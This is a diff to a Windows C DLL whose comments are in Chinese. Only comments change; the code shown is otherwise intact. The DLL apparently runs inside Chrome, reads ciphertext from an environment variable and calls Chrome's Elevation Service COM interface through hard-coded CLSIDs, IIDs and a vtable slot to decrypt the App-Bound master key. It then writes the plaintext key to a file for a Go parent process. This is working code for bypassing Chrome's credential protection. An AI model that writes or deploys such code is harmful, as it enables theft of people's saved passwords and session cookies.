@@ -11,7 +11,6 @@ typedef HRESULT(STDMETHODCALLTYPE *DecryptDataFn)(IUnknown *, BSTR, BSTR *, DWOR
 
 static HMODULE g_module;
 
-// read_env 读取宽字符环境变量
 static wchar_t *read_env(const wchar_t *name) {
     DWORD size = GetEnvironmentVariableW(name, NULL, 0);
     if (size == 0) {
@@ -28,7 +27,6 @@ static wchar_t *read_env(const wchar_t *name) {
     return value;
 }
 
-// decode_base64 解码环境变量中的密文
 static BOOL decode_base64(const wchar_t *input, BYTE **output, DWORD *output_size) {
     DWORD size = 0;
     if (!CryptStringToBinaryW(input, 0, CRYPT_STRING_BASE64, NULL, &size, NULL, NULL) || size == 0) {
@@ -46,7 +44,7 @@ static BOOL decode_base64(const wchar_t *input, BYTE **output, DWORD *output_siz
     *output_size = size;
     return TRUE;
 }
-// write_output 写出成功结果或错误信息
+
 static void write_output(const wchar_t *path, const BYTE *data, DWORD size) {
     HANDLE file = CreateFileW(path, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     if (file == INVALID_HANDLE_VALUE) {
@@ -57,12 +55,10 @@ static void write_output(const wchar_t *path, const BYTE *data, DWORD size) {
     CloseHandle(file);
 }
 
-// write_error 写出短错误码
 static void write_error(const wchar_t *path, const char *message) {
     write_output(path, (const BYTE *)message, (DWORD)lstrlenA(message));
 }
 
-// append_str 追加 ASCII 字符串，返回新的写入位置
 static char *append_str(char *dst, char *end, const char *src) {
     while (*src != '\0' && dst < end) {
         *dst++ = *src++;
@@ -70,7 +66,6 @@ static char *append_str(char *dst, char *end, const char *src) {
     return dst;
 }
 
-// append_hex32 追加 8 位小写十六进制数
 static char *append_hex32(char *dst, char *end, DWORD value) {
     static const char digits[] = "0123456789abcdef";
     for (int shift = 28; shift >= 0 && dst < end; shift -= 4) {
@@ -79,7 +74,6 @@ static char *append_hex32(char *dst, char *end, DWORD value) {
     return dst;
 }
 
-// append_dec 追加无符号十进制数
 static char *append_dec(char *dst, char *end, DWORD value) {
     char buf[16];
     int n = 0;
@@ -93,7 +87,6 @@ static char *append_dec(char *dst, char *end, DWORD value) {
     return dst;
 }
 
-// write_decrypt_error 写出带阶段、HRESULT 与系统错误码的诊断信息
 static void write_decrypt_error(const wchar_t *path, const char *stage, HRESULT hr, DWORD last_error) {
     char buf[96];
     char *p = buf;
@@ -108,7 +101,8 @@ static void write_decrypt_error(const wchar_t *path, const char *stage, HRESULT 
     write_error(path, buf);
 }
 
-// call_decrypt 调用 Chrome IElevator 解开 App-Bound 主密钥
+// call_decrypt 调用 Chrome Elevation Service COM 接口解开 App-Bound 主密钥
+// 优先请求 IElevator2Chrome，失败时回退至 IElevatorChrome
 static HRESULT call_decrypt(
     const BYTE *ciphertext,
     DWORD ciphertext_size,
@@ -117,6 +111,7 @@ static HRESULT call_decrypt(
     const char **stage_out,
     DWORD *last_error_out
 ) {
+    // Chrome Elevation Service CLSID 及通道接口 IID（IElevator2Chrome / IElevatorChrome）
     const IID clsid_chrome = {0x708860E0, 0xF641, 0x4611, {0x88, 0x95, 0x7D, 0x86, 0x7D, 0xD3, 0x67, 0x5B}};
     const IID iid_chrome_v2 = {0x1BF5208B, 0x295F, 0x4992, {0xB5, 0xF4, 0x3A, 0x9B, 0xB6, 0x49, 0x48, 0x38}};
     const IID iid_chrome_v1 = {0x463ABECF, 0x410D, 0x407F, {0x8A, 0xF5, 0x0D, 0xF3, 0x5A, 0x00, 0x5C, 0xC8}};
@@ -147,6 +142,8 @@ static HRESULT call_decrypt(
     }
     BSTR output = NULL;
     DWORD last_error = 0;
+    // COM vtable 槽位（IElevator2 继承 IElevator）：
+    // [0..2] IUnknown、[3] RunRecoveryCRXElevated、[4] EncryptData、[5] DecryptData
     void **vtable = *(void ***)object;
     DecryptDataFn decrypt_data = (DecryptDataFn)vtable[5];
     *stage_out = "decrypt";
@@ -170,7 +167,7 @@ static HRESULT call_decrypt(
     return S_OK;
 }
 
-// worker 解密后通知 Go 父进程
+// worker 读取环境变量中的密文并调用 IElevator 解密，将 32 字节明文或 "ERR ..." 写入输出文件后自卸载 DLL
 static DWORD WINAPI worker(LPVOID parameter) {
     (void)parameter;
     wchar_t *input_env = read_env(ABE_INPUT_ENV);
@@ -216,7 +213,7 @@ done:
     return 0;
 }
 
-// DllMain 启动独立工作线程
+// DllMain 避开加载器锁，仅在 DLL_PROCESS_ATTACH 时派生工作线程执行 COM 解密
 BOOL WINAPI DllMain(HINSTANCE instance, DWORD reason, LPVOID reserved) {
     (void)reserved;
     if (reason == DLL_PROCESS_ATTACH) {
